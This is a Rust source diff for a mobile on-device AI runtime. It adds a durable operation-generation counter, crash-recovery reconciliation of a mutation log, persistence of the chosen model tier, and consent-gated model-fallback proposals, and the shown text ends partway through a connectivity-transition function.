@@ -1253,6 +1253,8 @@ struct MobileRuntimeState {
     consumed_remote_decision_ids_order: std::collections::VecDeque<String>,
     pending_host_consent_proposals: std::collections::BTreeMap<String, PendingHostConsentProposal>,
     pending_bounded_approvals: std::collections::BTreeMap<String, PendingBoundedVoiceApproval>,
+    last_mutation_reconciliation: Option<crate::vault::MutationCheckpointReconciliationReport>,
+    runtime_continuity: Option<crate::vault::RuntimeContinuityRecord>,
     memory_pressure_downgraded: bool,
     allow_debug_test_seams: bool,
 }
@@ -1509,7 +1511,7 @@ struct SwMobileHandleInner {
 }
 
 impl SwMobileHandleInner {
-    fn new(mut runtime_state: MobileRuntimeState) -> Arc<Self> {
+    fn new(mut runtime_state: MobileRuntimeState, initial_op_generation: u64) -> Arc<Self> {
         let initial_thermal_code = match runtime_state.device_profile.thermal_state {
             ThermalState::Nominal => 0,
             ThermalState::Fair => 1,
@@ -1548,9 +1550,67 @@ impl SwMobileHandleInner {
             urgent_thermal_measured: AtomicBool::new(initial_thermal_measured),
             pending_urgent_sync: AtomicBool::new(false),
             rollback_recovery_pending: AtomicBool::new(false),
-            op_generation: AtomicU64::new(1),
+            op_generation: AtomicU64::new(initial_op_generation.max(1)),
             state: Mutex::new(runtime_state),
         })
+    }
+}
+
+/// Monotonically advance `op_generation` in BOTH RAM and encrypted `<vault>/op_generation_state.enc`
+/// so operation generations NEVER regress across app suspension or process death (`P0`/`P1`).
+fn advance_and_persist_op_generation(inner: &SwMobileHandleInner, vault: &EncryptedVault) -> u64 {
+    let mem_next = inner
+        .op_generation
+        .fetch_add(1, Ordering::AcqRel)
+        .saturating_add(1);
+    match vault.advance_durable_op_generation(mem_next) {
+        Ok(durable) => {
+            if durable > mem_next {
+                inner.op_generation.fetch_max(durable, Ordering::AcqRel);
+            }
+            durable.max(mem_next)
+        }
+        Err(_) => mem_next,
+    }
+}
+
+fn active_model_id_for_tier(state: &MobileRuntimeState) -> String {
+    match state.active_tier {
+        ModelTier::Tier1RouterOnly => crate::voice_router::TIER1_ROUTER_MODEL_ID.to_string(),
+        ModelTier::Tier2Builder1Gb => crate::voice_router::TIER2_BUILDER_MODEL_ID.to_string(),
+        ModelTier::Tier2BuilderSlq1_6Gb => {
+            crate::voice_router::TIER2_SLQ_BUILDER_MODEL_ID.to_string()
+        }
+        ModelTier::PairedLanOffload => state
+            .cached_builder_model_id
+            .clone()
+            .unwrap_or_else(|| crate::voice_router::TIER2_BUILDER_MODEL_ID.to_string()),
+        ModelTier::MedGemma2E4b => "medgemma-2-e4b-it".to_string(),
+    }
+}
+
+fn tier_label_str(tier: ModelTier) -> &'static str {
+    match tier {
+        ModelTier::Tier1RouterOnly => "tier1_router_only",
+        ModelTier::Tier2Builder1Gb => "tier2_builder_1gb",
+        ModelTier::Tier2BuilderSlq1_6Gb => "tier2_builder_slq",
+        ModelTier::PairedLanOffload => "paired_lan_offload",
+        ModelTier::MedGemma2E4b => "medgemma_2_e4b",
+    }
+}
+
+fn parse_continuity_model_tier(label: &str) -> Option<ModelTier> {
+    match label.trim().to_ascii_lowercase().as_str() {
+        "tier1_router_only" | "functiongemma-270m-it" | "boot-assistant" => {
+            Some(ModelTier::Tier1RouterOnly)
+        }
+        "tier2_builder_1gb" | "lfm3-1.7b-gsq-1gb" | "lfm3" => Some(ModelTier::Tier2Builder1Gb),
+        "tier2_builder_slq" | "tier2_builder_slq1_6gb" | "lfm3-1.7b-gsq-slq" | "slq" => {
+            Some(ModelTier::Tier2BuilderSlq1_6Gb)
+        }
+        "paired_lan_offload" => Some(ModelTier::PairedLanOffload),
+        "medgemma_2_e4b" | "medgemma-2-e4b-it" => Some(ModelTier::MedGemma2E4b),
+        _ => None,
     }
 }
 
@@ -2947,76 +3007,103 @@ pub unsafe fn sw_mobile_try_init_typed(
         .max_by_key(|s| s.created_at_ms)
         .map(|s| s.snapshot_id.clone());
 
+    // Reconcile any interrupted partial-mutation WAL (`mutation_checkpoint_wal.enc`) and load the
+    // durable monotonic `op_generation` + runtime continuity record BEFORE serving any FFI call!
+    let startup_mutation_reconciliation = vault
+        .reconcile_mutation_checkpoints_on_startup()
+        .map_err(|e| classify_vault_init_error(&e))?;
+    let durable_op_gen = vault
+        .load_durable_op_generation()
+        .map_err(|e| classify_vault_init_error(&e))?
+        .max(startup_mutation_reconciliation.durable_op_generation)
+        .max(1);
+    let runtime_continuity = vault
+        .load_runtime_continuity()
+        .map_err(|e| classify_vault_init_error(&e))?;
+    let restored_active_tier = runtime_continuity
+        .as_ref()
+        .and_then(|c| parse_continuity_model_tier(&c.selected_model_tier))
+        .filter(|t| {
+            !matches!(t, ModelTier::PairedLanOffload)
+                || ledger.privacy_mode == PrivacyMode::AllowPrivateLanPairing
+        })
+        .unwrap_or(ModelTier::Tier1RouterOnly);
+
     let Some(token) = allocate_next_handle_token() else {
         return Err(SwMobileInitDiagnostic::new(
             SwMobileInitErrorCode::IoError,
             "exhausted SwMobileHandle token space",
         ));
     };
-    let inner = SwMobileHandleInner::new(MobileRuntimeState {
-        vault,
-        ledger,
-        device_profile,
-        runtime_plan,
-        neural_slot: Some(neural),
-        cached_neural_status,
-        cached_health_capability,
-        cached_builder_kv_precision,
-        cached_kv_precision_override,
-        cached_router_device_group_id,
-        cached_gpu_backgrounded,
-        cached_router_model_id,
-        cached_builder_model_id,
-        cached_builder_max_context,
-        pending_pairing_session,
-        paired_mesh_session,
-        peripherals: PeripheralPolicyEngine::new(),
-        peripheral_inventory: None,
-        cached_device_service_map: None,
-        cached_device_metadata: None,
-        active_persona: PersonaId::default(),
-        last_event: LifecycleEvent::Foreground,
-        app_in_foreground: true,
-        active_tier: ModelTier::Tier1RouterOnly,
-        kv_cache_warm: false,
-        active_model_loaded: true,
-        latest_energy_snapshot: None,
-        last_benchmark_records: Vec::new(),
-        ephemeral_health_session: EphemeralHealthSession::default(),
-        burnable_tracker: BurnableSessionTracker::default(),
-        social_airlock: SocialAirlockEngine::new(),
-        user_prefs,
-        local_triggers,
-        tx_provenance,
-        biometric_challenges: BiometricIntentChallengeStore::new(),
-        pending_biometric_meta: std::collections::BTreeMap::new(),
-        verified_biometric_grants: Vec::new(),
-        chain_snapshots,
-        pending_chain_recovery_snapshots: std::collections::BTreeSet::new(),
-        last_chain_snapshot_id,
-        #[cfg(test)]
-        chain_snapshot_seq: 0,
-        sculpt_styles: std::collections::BTreeMap::new(),
-        sculpt_history: std::collections::BTreeMap::new(),
-        sculpt_suggestions: std::collections::BTreeMap::new(),
-        vault_health,
-        vault_migration_report,
-        assistant_threads: AssistantSessionManager::new(),
-        smart_coach,
-        verified_approval_cards: std::collections::BTreeMap::new(),
-        unverified_approval_card_ids: std::collections::BTreeSet::new(),
-        pending_remote_decisions: std::collections::BTreeMap::new(),
-        consumed_remote_decisions: std::collections::BTreeSet::new(),
-        consumed_remote_decisions_order: std::collections::VecDeque::new(),
-        expired_or_rejected_remote_decisions: std::collections::BTreeSet::new(),
-        expired_or_rejected_remote_decisions_order: std::collections::VecDeque::new(),
-        consumed_remote_decision_ids: std::collections::BTreeSet::new(),
-        consumed_remote_decision_ids_order: std::collections::VecDeque::new(),
-        pending_host_consent_proposals: std::collections::BTreeMap::new(),
-        pending_bounded_approvals: std::collections::BTreeMap::new(),
-        memory_pressure_downgraded: false,
-        allow_debug_test_seams: false,
-    });
+    let inner = SwMobileHandleInner::new(
+        MobileRuntimeState {
+            vault,
+            ledger,
+            device_profile,
+            runtime_plan,
+            neural_slot: Some(neural),
+            cached_neural_status,
+            cached_health_capability,
+            cached_builder_kv_precision,
+            cached_kv_precision_override,
+            cached_router_device_group_id,
+            cached_gpu_backgrounded,
+            cached_router_model_id,
+            cached_builder_model_id,
+            cached_builder_max_context,
+            pending_pairing_session,
+            paired_mesh_session,
+            peripherals: PeripheralPolicyEngine::new(),
+            peripheral_inventory: None,
+            cached_device_service_map: None,
+            cached_device_metadata: None,
+            active_persona: PersonaId::default(),
+            last_event: LifecycleEvent::Foreground,
+            app_in_foreground: true,
+            active_tier: restored_active_tier,
+            kv_cache_warm: false,
+            active_model_loaded: true,
+            latest_energy_snapshot: None,
+            last_benchmark_records: Vec::new(),
+            ephemeral_health_session: EphemeralHealthSession::default(),
+            burnable_tracker: BurnableSessionTracker::default(),
+            social_airlock: SocialAirlockEngine::new(),
+            user_prefs,
+            local_triggers,
+            tx_provenance,
+            biometric_challenges: BiometricIntentChallengeStore::new(),
+            pending_biometric_meta: std::collections::BTreeMap::new(),
+            verified_biometric_grants: Vec::new(),
+            chain_snapshots,
+            pending_chain_recovery_snapshots: std::collections::BTreeSet::new(),
+            last_chain_snapshot_id,
+            #[cfg(test)]
+            chain_snapshot_seq: 0,
+            sculpt_styles: std::collections::BTreeMap::new(),
+            sculpt_history: std::collections::BTreeMap::new(),
+            sculpt_suggestions: std::collections::BTreeMap::new(),
+            vault_health,
+            vault_migration_report,
+            assistant_threads: AssistantSessionManager::new(),
+            smart_coach,
+            verified_approval_cards: std::collections::BTreeMap::new(),
+            unverified_approval_card_ids: std::collections::BTreeSet::new(),
+            pending_remote_decisions: std::collections::BTreeMap::new(),
+            consumed_remote_decisions: std::collections::BTreeSet::new(),
+            consumed_remote_decisions_order: std::collections::VecDeque::new(),
+            expired_or_rejected_remote_decisions: std::collections::BTreeSet::new(),
+            expired_or_rejected_remote_decisions_order: std::collections::VecDeque::new(),
+            consumed_remote_decision_ids: std::collections::BTreeSet::new(),
+            consumed_remote_decision_ids_order: std::collections::VecDeque::new(),
+            pending_host_consent_proposals: std::collections::BTreeMap::new(),
+            pending_bounded_approvals: std::collections::BTreeMap::new(),
+            last_mutation_reconciliation: Some(startup_mutation_reconciliation),
+            runtime_continuity,
+            memory_pressure_downgraded: false,
+            allow_debug_test_seams: false,
+        },
+        durable_op_gen,
+    );
     {
         let mut reg = live_handles_registry()
             .write()
@@ -5475,6 +5562,47 @@ fn execute_voice_command_ffi(
                                 "ledger": state.ledger,
                             }));
                         }
+                    } else if matches!(
+                        effective_tool_name.as_str(),
+                        "switch_model_tier" | "switch_model"
+                    ) {
+                        let req_tier = sanitized_args_val
+                            .get("tier")
+                            .or_else(|| sanitized_args_val.get("model_id"))
+                            .or_else(|| sanitized_args_val.get("model"))
+                            .or_else(|| sanitized_args_val.get("target_tier"))
+                            .and_then(Value::as_str)
+                            .unwrap_or("tier2_builder_1gb");
+                        let req_lan = req_tier.trim().to_ascii_lowercase().contains("paired_lan")
+                            || req_tier.trim().eq_ignore_ascii_case("lan");
+                        if req_lan {
+                            if let Err(policy_err) = enforce_central_execution_policy(
+                                &op_guard.inner,
+                                &mut state,
+                                CentralPolicyScope::LanOffload,
+                            ) {
+                                let _ = state.vault.save_privacy_ledger(&state.ledger);
+                                return Ok(json!({
+                                    "ok": false,
+                                    "executed": false,
+                                    "decision": "rejected",
+                                    "error_code": "lan_offload_policy_blocked",
+                                    "tool": effective_tool_name,
+                                    "side_effects_executed": false,
+                                    "op_generation": current_op_gen,
+                                    "inference_mode": route_outcome.telemetry.inference_mode,
+                                    "command": route_outcome.command,
+                                    "router_telemetry": route_outcome.telemetry,
+                                    "requested_tier": req_tier,
+                                    "error": policy_err,
+                                    "active_tier": state.active_tier,
+                                    "active_model_id": active_model_id_for_tier(&state),
+                                    "silent_substitution_blocked": true,
+                                    "neural": state.neural_status_json(),
+                                    "ledger": state.ledger,
+                                }));
+                            }
+                        }
                     }
 
                     if let Some(host_approval_in) = host_approval_opt {
@@ -5579,6 +5707,53 @@ fn execute_voice_command_ffi(
                                 }
                                 "download_model" => {
                                     obj.insert("downloaded".to_string(), json!(false));
+                                }
+                                "switch_model_tier" | "switch_model" => {
+                                    let proposed_tier = sanitized_args_val
+                                        .get("tier")
+                                        .or_else(|| sanitized_args_val.get("model_id"))
+                                        .or_else(|| sanitized_args_val.get("model"))
+                                        .or_else(|| sanitized_args_val.get("target_tier"))
+                                        .and_then(Value::as_str)
+                                        .unwrap_or("tier2_builder_1gb");
+                                    let active_model = active_model_id_for_tier(&state);
+                                    let proposed_policy =
+                                        crate::neural::model_role_policy_for(proposed_tier);
+                                    let posture_change = if proposed_tier
+                                        .to_ascii_lowercase()
+                                        .contains("paired_lan")
+                                    {
+                                        "sovereign_device_only -> allow_private_lan_pairing"
+                                    } else {
+                                        "unchanged"
+                                    };
+                                    obj.insert("requires_user_consent".to_string(), json!(true));
+                                    obj.insert(
+                                        "silent_substitution_blocked".to_string(),
+                                        json!(true),
+                                    );
+                                    obj.insert("active_tier".to_string(), json!(state.active_tier));
+                                    obj.insert("active_model_id".to_string(), json!(active_model));
+                                    obj.insert("proposed_tier".to_string(), json!(proposed_tier));
+                                    obj.insert(
+                                        "proposed_model_id".to_string(),
+                                        json!(proposed_policy.model_id),
+                                    );
+                                    obj.insert(
+                                        "proposed_role_policy".to_string(),
+                                        json!(proposed_policy),
+                                    );
+                                    obj.insert(
+                                        "proposed_fallback_reason".to_string(),
+                                        json!(format!(
+                                            "Model switch from '{}' to '{}' requires explicit user consent before changing assistant or privacy posture.",
+                                            active_model, proposed_tier
+                                        )),
+                                    );
+                                    obj.insert(
+                                        "privacy_posture_change".to_string(),
+                                        json!(posture_change),
+                                    );
                                 }
                                 _ => {}
                             }
@@ -6388,6 +6563,33 @@ fn execute_voice_command_ffi(
                                     "failed to persist privacy ledger after tier switch: {err}"
                                 ));
                             }
+                            let new_op_gen =
+                                advance_and_persist_op_generation(&op_guard.inner, &state.vault);
+                            let active_model_after = active_model_id_for_tier(&state);
+                            let prev_cont = state.runtime_continuity.clone();
+                            let updated_cont = crate::vault::RuntimeContinuityRecord {
+                                schema_version: 1,
+                                selected_model_tier: tier_label_str(state.active_tier).to_string(),
+                                selected_model_id: active_model_after.clone(),
+                                privacy_mode: format!("{:?}", state.ledger.privacy_mode),
+                                connectivity_state: prev_cont
+                                    .as_ref()
+                                    .map(|c| c.connectivity_state.clone())
+                                    .unwrap_or_else(|| "offline".to_string()),
+                                pending_task_id: prev_cont
+                                    .as_ref()
+                                    .and_then(|c| c.pending_task_id.clone()),
+                                pending_task_prompt: prev_cont
+                                    .as_ref()
+                                    .and_then(|c| c.pending_task_prompt.clone()),
+                                pending_task_target_app_id: prev_cont
+                                    .as_ref()
+                                    .and_then(|c| c.pending_task_target_app_id.clone()),
+                                op_generation: new_op_gen,
+                                updated_at_ms: now_ffi_unix_ms(),
+                            };
+                            let _ = state.vault.save_runtime_continuity(&updated_cont);
+                            state.runtime_continuity = Some(updated_cont);
                             let neural_status = state.neural_status_json();
                             let persona_out = render_persona_copy(
                                 active_persona,
@@ -6404,6 +6606,7 @@ fn execute_voice_command_ffi(
                             );
                             Ok(json!({
                                 "ok": true,
+                                "executed": true,
                                 "tool": tool,
                                 "inference_mode": route_outcome.telemetry.inference_mode,
                                 "command": route_outcome.command,
@@ -6411,6 +6614,10 @@ fn execute_voice_command_ffi(
                                 "requested_tier": requested_tier,
                                 "switch_report": switch_report,
                                 "active_tier": state.active_tier,
+                                "active_model_id": active_model_after,
+                                "op_generation": new_op_gen,
+                                "committed_approval_id": committed_approval_id,
+                                "silent_substitution_blocked": true,
                                 "neural": neural_status,
                                 "persona_id": persona_out.persona_id,
                                 "persona_caption": persona_out.caption,
@@ -8023,10 +8230,7 @@ fn execute_microapp_rollback_for_handle(
         .rollback_recovery_pending
         .store(effective_recovery_pending, Ordering::Release);
     let op_generation = if report.wal_persisted || report.result.is_ok() {
-        inner
-            .op_generation
-            .fetch_add(1, Ordering::AcqRel)
-            .saturating_add(1)
+        advance_and_persist_op_generation(inner, &state.vault)
     } else {
         inner.op_generation.load(Ordering::Acquire)
     };
@@ -13578,10 +13782,7 @@ fn complete_pending_rollback_recovery_for_handle(
             inner
                 .rollback_recovery_pending
                 .store(true, Ordering::Release);
-            let next_gen = inner
-                .op_generation
-                .fetch_add(1, Ordering::AcqRel)
-                .saturating_add(1);
+            let next_gen = advance_and_persist_op_generation(inner, &state.vault);
             return HandleRollbackRecoveryOutcome {
                 ok: false,
                 recovered_workspaces: 0,
@@ -13606,10 +13807,7 @@ fn complete_pending_rollback_recovery_for_handle(
                 inner
                     .rollback_recovery_pending
                     .store(true, Ordering::Release);
-                let next_gen = inner
-                    .op_generation
-                    .fetch_add(1, Ordering::AcqRel)
-                    .saturating_add(1);
+                let next_gen = advance_and_persist_op_generation(inner, &state.vault);
                 return HandleRollbackRecoveryOutcome {
                     ok: false,
                     recovered_workspaces: 0,
@@ -13643,10 +13841,7 @@ fn complete_pending_rollback_recovery_for_handle(
         || recovered_workspaces > 0
         || recovered_micro_apps > 0
     {
-        inner
-            .op_generation
-            .fetch_add(1, Ordering::AcqRel)
-            .saturating_add(1)
+        advance_and_persist_op_generation(inner, &state.vault)
     } else {
         inner.op_generation.load(Ordering::Acquire)
     };
@@ -13788,10 +13983,7 @@ pub unsafe extern "C" fn sw_mobile_workspace_rollback(
             .rollback_recovery_pending
             .store(effective_recovery_pending, Ordering::Release);
         let op_generation = if report.wal_persisted {
-            inner
-                .op_generation
-                .fetch_add(1, Ordering::AcqRel)
-                .saturating_add(1)
+            advance_and_persist_op_generation(&inner, &state.vault)
         } else {
             inner.op_generation.load(Ordering::Acquire)
         };
@@ -25457,6 +25649,419 @@ pub(crate) unsafe fn sw_mobile_set_active_models_for_test(
         }
         state.refresh_neural_caches();
     }
+}
+
+/// Commit a guarded Micro-App mutation fenced by `expected_op_generation`, persisting an
+/// encrypted pre-commit WAL (`mutation_checkpoint_wal.enc`), verifying on-disk `bundle.enc`
+/// SHA-256, and advancing durable monotonic `op_generation` (`Omni CPU` 5-step crash-recovery gate).
+///
+/// Request JSON fields:
+/// - `mutation_id`: unique non-empty string (`1..=128` chars)
+/// - `expected_op_generation`: required `u64` (fails closed with `stale_op_generation` if mismatched)
+/// - `bundle`: valid `MicroAppBundle` JSON object
+/// - `pending_task_id` (optional): pending task identifier recorded in the checkpoint WAL
+/// - `interrupt_before_ack` (optional bool, default `false`): when `true`, commits the encrypted
+///   bundle + durable `op_generation` + `CommittedUnacked` WAL and returns without acknowledging
+///   so physical crash/process-kill tests can verify relaunch reconciliation & stale-completion fencing.
+///
+/// # Safety
+/// - `handle` must be a valid pointer returned by [`sw_mobile_init`] (or `NULL`).
+/// - `req_json_utf8` must be a valid NUL-terminated UTF-8 JSON string (or `NULL`).
+/// - Caller must free the returned string via [`sw_mobile_free_string`].
+#[no_mangle]
+pub unsafe extern "C" fn sw_mobile_commit_guarded_mutation_json(
+    handle: *mut SwMobileHandle,
+    req_json_utf8: *const c_char,
+) -> *mut c_char {
+    json_ffi_boundary(|| {
+        let mut state = lock_handle(handle)?;
+        enforce_burnable_ttl_if_expired(&mut state);
+        let inner = Arc::clone(&state._op_guard.inner);
+        if is_rollback_recovery_pending(&inner, &state) {
+            return Ok(pending_rollback_recovery_rejection_json(&inner, &state));
+        }
+        let raw = read_c_str(req_json_utf8)?;
+        let req: Value = serde_json::from_str(raw)
+            .map_err(|e| format!("invalid guarded mutation request JSON: {e}"))?;
+        let mutation_id = req
+            .get("mutation_id")
+            .and_then(Value::as_str)
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .ok_or_else(|| "missing required non-empty 'mutation_id'".to_string())?;
+        let current_op_gen = inner.op_generation.load(Ordering::Acquire);
+        let Some(expected_op_gen) = req.get("expected_op_generation").and_then(Value::as_u64)
+        else {
+            return Ok(json!({
+                "ok": false,
+                "executed": false,
+                "error_code": "expected_op_generation_required",
+                "error": "guarded mutation requires explicit integer 'expected_op_generation'",
+                "op_generation": current_op_gen,
+                "side_effects_executed": false,
+                "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+            }));
+        };
+        if expected_op_gen != current_op_gen {
+            return Ok(json!({
+                "ok": false,
+                "executed": false,
+                "error_code": "stale_op_generation",
+                "error": format!(
+                    "stale completion or write rejected: expected_op_generation={expected_op_gen} != current durable op_generation={current_op_gen}"
+                ),
+                "expected_op_generation": current_op_gen,
+                "provided_op_generation": expected_op_gen,
+                "op_generation": current_op_gen,
+                "side_effects_executed": false,
+                "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+            }));
+        }
+        let bundle_val = req
+            .get("bundle")
+            .cloned()
+            .ok_or_else(|| "missing required 'bundle' MicroAppBundle object".to_string())?;
+        let bundle: MicroAppBundle = serde_json::from_value(bundle_val)
+            .map_err(|e| format!("invalid MicroAppBundle JSON: {e}"))?;
+        let pending_task_id = req.get("pending_task_id").and_then(Value::as_str);
+        let interrupt_before_ack = req
+            .get("interrupt_before_ack")
+            .and_then(Value::as_bool)
+            .unwrap_or(false);
+        let selected_tier_label = tier_label_str(state.active_tier);
+        match state.vault.commit_guarded_microapp_mutation_with_wal(
+            mutation_id,
+            expected_op_gen,
+            &bundle,
+            selected_tier_label,
+            pending_task_id,
+            interrupt_before_ack,
+        ) {
+            Ok(report) => {
+                inner
+                    .op_generation
+                    .fetch_max(report.committed_op_generation, Ordering::AcqRel);
+                Ok(json!({
+                    "ok": true,
+                    "executed": true,
+                    "mutation_id": report.mutation_id,
+                    "app_id": report.app_id,
+                    "previous_op_generation": report.previous_op_generation,
+                    "op_generation": report.committed_op_generation,
+                    "committed_op_generation": report.committed_op_generation,
+                    "post_bundle_sha256": report.post_bundle_sha256,
+                    "post_bundle_version": report.post_bundle_version,
+                    "stage": report.stage,
+                    "interrupted_before_ack": report.interrupted_before_ack,
+                    "side_effects_executed": true,
+                    "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+                }))
+            }
+            Err(VaultError::CasConflict {
+                expected, actual, ..
+            }) => {
+                inner.op_generation.fetch_max(actual, Ordering::AcqRel);
+                Ok(json!({
+                    "ok": false,
+                    "executed": false,
+                    "error_code": "stale_op_generation",
+                    "error": format!(
+                        "stale completion rejected by vault CAS: expected={expected}, actual={actual}"
+                    ),
+                    "expected_op_generation": actual,
+                    "provided_op_generation": expected,
+                    "op_generation": actual,
+                    "side_effects_executed": false,
+                    "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+                }))
+            }
+            Err(err) => Err(err.to_string()),
+        }
+    })
+}
+
+/// Inspect and reconcile any interrupted partial-mutation checkpoint WAL (`mutation_checkpoint_wal.enc`)
+/// and report whether checkpoint state, durable `op_generation`, and on-disk `bundle.enc` SHA-256 agree.
+///
+/// # Safety
+/// - `handle` must be a valid pointer returned by [`sw_mobile_init`] (or `NULL`).
+/// - Caller must free the returned string via [`sw_mobile_free_string`].
+#[no_mangle]
+pub unsafe extern "C" fn sw_mobile_reconcile_mutation_checkpoints_json(
+    handle: *mut SwMobileHandle,
+) -> *mut c_char {
+    json_ffi_boundary(|| {
+        let mut state = lock_handle(handle)?;
+        enforce_burnable_ttl_if_expired(&mut state);
+        let inner = Arc::clone(&state._op_guard.inner);
+        let live_report = state
+            .vault
+            .reconcile_mutation_checkpoints_on_startup()
+            .map_err(|e| e.to_string())?;
+        inner
+            .op_generation
+            .fetch_max(live_report.durable_op_generation, Ordering::AcqRel);
+        let startup_report = state.last_mutation_reconciliation.clone();
+        let active_wal = state
+            .vault
+            .load_active_mutation_checkpoint_wal()
+            .map_err(|e| e.to_string())?;
+        let durable_op_gen = inner.op_generation.load(Ordering::Acquire);
+        Ok(json!({
+            "ok": true,
+            "op_generation": durable_op_gen,
+            "durable_op_generation": durable_op_gen,
+            "startup_reconciliation": startup_report,
+            "reconciliation": live_report,
+            "active_wal_stage": active_wal.as_ref().map(|w| w.stage),
+            "active_wal_mutation_id": active_wal.as_ref().map(|w| w.mutation_id.clone()),
+            "active_wal_app_id": active_wal.as_ref().map(|w| w.app_id.clone()),
+            "active_wal_committed_op_generation": active_wal.as_ref().map(|w| w.committed_op_generation),
+            "active_wal_post_bundle_sha256": active_wal.as_ref().and_then(|w| w.post_bundle_sha256.clone()),
+            "consistent": live_report.consistent
+                && startup_report.as_ref().is_none_or(|s| s.consistent),
+            "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+        }))
+    })
+}
+
+/// Propose a model fallback explicitly (NEVER silently substituting models!) while enforcing
+/// role-specific policy (`P0`/`P1`):
+/// - Rejects FunctionGemma as a general conversational fallback.
+/// - Rejects Bonsai/Inkling production agent onboarding.
+/// - Rejects unverified SLQ/Omni automatic substitution unless explicitly opted in.
+/// - Returns active model, proposed model, explicit reason, privacy-posture delta, and a
+///   single-use, payload-and-`op_generation`-bound approval descriptor requiring user consent!
+///
+/// # Safety
+/// - `handle` must be a valid pointer returned by [`sw_mobile_init`] (or `NULL`).
+/// - `req_json_utf8` must be a valid NUL-terminated UTF-8 JSON string (or `NULL`).
+/// - Caller must free the returned string via [`sw_mobile_free_string`].
+#[no_mangle]
+pub unsafe extern "C" fn sw_mobile_propose_model_fallback_json(
+    handle: *mut SwMobileHandle,
+    req_json_utf8: *const c_char,
+) -> *mut c_char {
+    json_ffi_boundary(|| {
+        let mut state = lock_handle(handle)?;
+        enforce_burnable_ttl_if_expired(&mut state);
+        let inner = Arc::clone(&state._op_guard.inner);
+        let current_op_gen = inner.op_generation.load(Ordering::Acquire);
+        let raw = read_c_str(req_json_utf8)?;
+        let req: Value = serde_json::from_str(raw)
+            .map_err(|e| format!("invalid model fallback proposal JSON: {e}"))?;
+        let proposed_model = req
+            .get("proposed_model")
+            .or_else(|| req.get("proposed_tier"))
+            .and_then(Value::as_str)
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .ok_or_else(|| "missing required 'proposed_model' or 'proposed_tier'".to_string())?;
+        let reason = req
+            .get("reason")
+            .and_then(Value::as_str)
+            .unwrap_or("")
+            .trim();
+        let purpose = req
+            .get("purpose")
+            .and_then(Value::as_str)
+            .unwrap_or("conversational_fallback");
+        let allow_parity_override = req
+            .get("allow_parity_gated_override")
+            .and_then(Value::as_bool)
+            .unwrap_or(false);
+        let active_model = active_model_id_for_tier(&state);
+        let active_tier_str = tier_label_str(state.active_tier);
+        match crate::neural::validate_model_fallback_proposal(
+            &active_model,
+            proposed_model,
+            purpose,
+            reason,
+            allow_parity_override,
+        ) {
+            Err((code, msg)) => Ok(json!({
+                "ok": false,
+                "executed": false,
+                "decision": "rejected",
+                "error_code": code,
+                "error": msg,
+                "active_tier": active_tier_str,
+                "active_model_id": active_model,
+                "proposed_model_id": proposed_model,
+                "silent_substitution_blocked": true,
+                "side_effects_executed": false,
+                "op_generation": current_op_gen,
+                "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+            })),
+            Ok(policy) => {
+                let norm_args = json!({ "tier": proposed_model });
+                let eval = crate::voice_router::BoundedFunctionGemmaPolicyGate::new()
+                    .evaluate_structured_proposal(
+                        &[("switch_model_tier", &norm_args)],
+                        reason,
+                        false,
+                    );
+                let Some(descriptor) = eval.approval_descriptor else {
+                    return Ok(json!({
+                        "ok": false,
+                        "executed": false,
+                        "decision": "rejected",
+                        "error_code": eval.rejection_code.unwrap_or_else(|| "fallback_policy_rejected".to_string()),
+                        "error": eval.rejection_reason.unwrap_or_else(|| "fallback proposal rejected".to_string()),
+                        "active_tier": active_tier_str,
+                        "active_model_id": active_model,
+                        "proposed_model_id": policy.model_id,
+                        "silent_substitution_blocked": true,
+                        "side_effects_executed": false,
+                        "op_generation": current_op_gen,
+                        "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+                    }));
+                };
+                let approval_id = stage_pending_bounded_approval(
+                    &mut state,
+                    &descriptor,
+                    None,
+                    None,
+                    current_op_gen,
+                );
+                let posture_change = if proposed_model.to_ascii_lowercase().contains("paired_lan") {
+                    "sovereign_device_only -> allow_private_lan_pairing"
+                } else {
+                    "unchanged"
+                };
+                Ok(json!({
+                    "ok": true,
+                    "executed": false,
+                    "decision": "requires_user_approval",
+                    "requires_user_consent": true,
+                    "silent_substitution_blocked": true,
+                    "side_effects_executed": false,
+                    "active_tier": active_tier_str,
+                    "active_model_id": active_model,
+                    "proposed_model_id": policy.model_id,
+                    "proposed_role_policy": policy,
+                    "proposed_fallback_reason": reason,
+                    "privacy_posture_change": posture_change,
+                    "approval_id": approval_id,
+                    "approval_binding_sha256": descriptor.approval_binding_sha256,
+                    "approval_descriptor": descriptor,
+                    "op_generation": current_op_gen,
+                    "cloud_egress_bytes": state.ledger.cloud_bytes_sent,
+                }))
+            }
+        }
+    })
+}
+
+/// Record an offline/online connectivity transition while preserving the user-selected model,
+/// privacy posture, and any pending task across connectivity loss and recovery (`P0`).
+///
+/// # Safety
+/// - `handle` must be a valid pointer returned by [`sw_mobile_init`] (or `NULL`).
+/// - `req_json_utf8` must be a valid NUL-terminated UTF-8 JSON string (or `NULL`).
+/// - Caller must free the returned string via [`sw_mobile_free_string`].
+#[no_mangle]
+pub unsafe extern "C" fn sw_mobile_notify_connectivity_transition_json(
+    handle: *mut SwMobileHandle,
+    req_json_utf8: *const c_char,
+) -> *mut c_char {
+    json_ffi_boundary(|| {
+        let mut state = lock_handle(handle)?;
+        enforce_burnable_ttl_if_expired(&mut state);
+        let inner = Arc::clone(&state._op_guard.inner);
+        let current_op_gen = inner.op_generation.load(Ordering::Acquire);
+        let raw = read_c_str(req_json_utf8)?;
+        let req: Value = serde_json::from_str(raw)
+            .map_err(|e| format!("invalid connectivity transition JSON: {e}"))?;
+        let online = req.get("online").and_then(Value::as_bool).unwrap_or(false);
+        let conn_label = if online { "online" } else { "offline" };
+        let prev = state.runtime_continuity.clone();
+        let active_tier_before = state.active_tier;
+        let active_model_before = active_model_id_for_tier(&state);
+        let pending_task_id = req
+            .get("pending_task_id")
+            .and_then(Value::as_str)
+            .map(str::to_string)
+            .or_else(|| prev.as_ref().and_then(|c| c.pending_task_id.clone()));
+        let pending_task_prompt = req
+            .get("pending_task_prompt")
+            .and_then(Value::as_str)
+            .map(str::to_string)
+            .or_else(|| prev.as_ref().and_then(|c| c.pending_task_prompt.clone()));
